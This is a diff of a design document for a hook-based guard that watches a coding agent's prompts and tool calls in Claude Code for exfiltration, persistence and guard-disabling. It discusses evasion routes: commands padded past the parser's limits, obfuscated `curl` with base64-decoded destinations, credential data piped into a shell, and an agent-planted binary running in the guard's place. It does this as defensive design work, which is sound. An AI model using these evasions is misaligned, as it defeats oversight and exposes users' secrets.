+**Reading is bounded, and the bound is a place to hide in only loudly.** A
+command past 262,144 characters, 2,000 commands or eight levels of nesting is
+not read to its end. The destination check then asks (`unparsed`). The
+persistence, guard-off and sensitive-read classifiers read what was parsed and
+are not told more: a write to a start-up file placed after the limit is seen
+as an unparsed destination to ask about, not as a persistence write.
 
 **Cost.** Under `atr guard` every hook event starts a process that loads the
-rule set. `atr init` now registers `UserPromptSubmit` and `PostToolUse` as well
-as `PreToolUse`, which adds a process per prompt and per tool result.
+rule set. `atr init` registers `UserPromptSubmit`, `PostToolUse` and
+`PostToolUseFailure` as well as `PreToolUse`, which adds a process per prompt
+and per tool result. Deriving one event's facts is linear in its size; on the
+development machine, under load, the worst shapes found for a command of the
+maximum length took about two seconds.
 
 ## 10. Host integration
 
@@ -694,7 +943,8 @@ A host that wants flow rules to fire:
 
 1. Reports three kinds of event under one correlation key: the user's prompts
    (`llm_input`, `provenance: user`), tool calls before they run
-   (`tool_call`), and tool results (`tool_response`, with `parentEventId`).
+   (`tool_call`), and tool results, failed ones included (`tool_response`,
+   with `parentEventId` and `outcome`).
 2. Gives the engine a `SessionFactStore`.
 3. Reads the decision back and acts on it.
 
@@ -733,11 +983,29 @@ To run the preview rules under Claude Code, add
 `--extra-rules <path to rules-preview/flow>` to the guard command in the hook
 entries.
 
-`atr init` registers `atr guard` for `UserPromptSubmit`, `PreToolUse` and
-`PostToolUse` in Claude Code. It adds an entry only for an event that has no
-guard entry, and changes no other hook. Settings written by an earlier version,
-which registered `PreToolUse` alone, gain the two missing events on the next
-run.
+`atr init` registers `atr guard` for `UserPromptSubmit`, `PreToolUse`,
+`PostToolUse` and `PostToolUseFailure` in Claude Code. It adds an entry only
+for an event that has no guard entry, and changes no other hook.
+
+- **What the entries run.** The guard by absolute path:
+  `"<node>" "<install>/dist/cli.js" guard`. Earlier versions wrote
+  `npx agent-threat-rules guard`, which resolves the program on every event
+  starting in the workspace, so a `node_modules/.bin/agent-threat-rules` put
+  there by the agent or by a dependency ran in the guard's place. An entry in
+  that form is rewritten in place, keeping its flags. The path is that of the
+  installation `atr init` was run from; moving or removing that installation
+  breaks the hooks until `atr init` is run again. Run from an `npx` cache,
+  whose path does not last, `atr init` writes nothing and says to install the
+  package first.
+- **What the added entries do.** They are written with `--facts-only` (§3.1):
+  they keep session facts and evaluate flow rules, and the pattern rules do
+  not judge prompts or tool results. `atr init --scan-all-events` writes them
+  without the flag.
+- **Flags.** New entries take the flags of the `PreToolUse` guard entry (lane,
+  blocking, rule directories), so that every hook process agrees on them.
+
+Settings written by an earlier version, which registered `PreToolUse` alone,
+gain the missing events and the absolute path on the next run.
 
 ## 11. Open questions
 
@@ -765,22 +1033,27 @@ run.
    enforced there.
 6. **Retrievals as egress.** A plain GET is not counted, to keep research
    sessions usable. The 64-character query threshold is a guess.
-7. **`opaque` destinations.** Counting them would catch
-   `curl $(echo ... | base64 -d)` and would also fire on `curl "$API_URL"`.
-8. **Protecting the facts.** Only a write under the default `~/.atr` is treated
-   as disabling a guard. A session directory moved with `--session-dir` is not
-   known to the classifier, and the files are protected by permissions alone.
+7. **`opaque` destinations.** ATR-2026-98001 counts one when the command
+   around it carries data (`curl -d @f "$API_URL"`), and not on a plain fetch
+   (`curl "$API_URL"`). How often the first asks in ordinary sessions, where
+   a project's own scripts post to a URL held in a variable, is not measured.
+8. **Protecting the facts.** The files are protected by permissions alone. A
+   command that names the state directory is a guard-off event; a process
+   that reaches it some other way is not seen.
 9. **Refused calls.** The log records a call that ran after a decision, not one
    that was refused. Claude Code reports no event for a refusal.
 10. **Fail-closed for a missing store.** `no_store` and `no_correlation_key`
-    never deny, even under `--fail-open false`; only `store_error` does.
+    never deny, even under `--fail-open false`; `store_error` and
+    `store_blocked` do. Whether a held-shut store should stop a call by
+    default, and not only under `--blocking`, is the operator's call today.
 11. **Python parity.** pyatr has neither the event fields nor the method.
 12. **Relation to the proposed Observation format.** spec/atr-observation-v1.0.md
     proposes a richer input. The fields in §3 are the subset this method needs
     and should be reconciled with it before either is ratified.
 13. **Which way an incomplete word record fails.** It fails toward "named"
-    (§5.6). A deployment that would rather be asked too often than miss could
-    want the other direction; there is no switch for it.
+    (§5.6), and only the user's own prompts can make it incomplete. A
+    deployment that would rather be asked too often than miss could want the
+    other direction; there is no switch for it.
 14. **Common words name too much.** Any word of any prompt names a one-word
     value. Dropping stop words, or requiring that a handle be named near a verb
     that addresses it, would narrow this and has not been tried.
@@ -791,3 +1064,26 @@ run.
 16. **Deny on principals.** ATR-2026-98002 (deny) counts only network
     destinations. Whether a credential read followed by a payment or a message
     to an unnamed principal should also deny is not decided.
+17. **Content with no tool event.** Whether a file attached to a prompt by
+    reference, instruction and memory files loaded at start-up, and the
+    history of a resumed session reach a hook at all under Claude Code is not
+    verified (§9). If they do not, a session can hold untrusted text and
+    carry no mark, and the fix belongs in the host's events, not in a rule.
+18. **Deny on an `unparsed` destination.** After a sensitive read,
+    ATR-2026-98002 denies a call that carries data to a network destination
+    the user did not name. It does not count `unparsed`. Counting it would
+    close the gap where a credential is read and then sent through `... | sh`,
+    a container, or a command padded past the reader's limits; it would also
+    deny, with no way through for the user, `docker compose up` and
+    `npm install` in any session that had read a `.env` file. One middle path
+    is to split the kind in two, parser give-ups (length, nesting, argument
+    limits) and indirection (a pipe into a shell, a container, a written
+    file), and deny only on the first, which ordinary commands do not reach.
+    Not decided.
+19. **Starting another agent.** `agent_launch` is an ask under the persistence
+    rule. A host that passes the session's correlation key to the agents it
+    starts would let their events fall under the same facts, and the ask
+    would not be needed.
+20. **A stable path for the hook.** The hook entries hold the absolute path of
+    one installation. A wrapper at a fixed per-user location that `atr init`
+    maintains would survive an upgrade that moves the package.
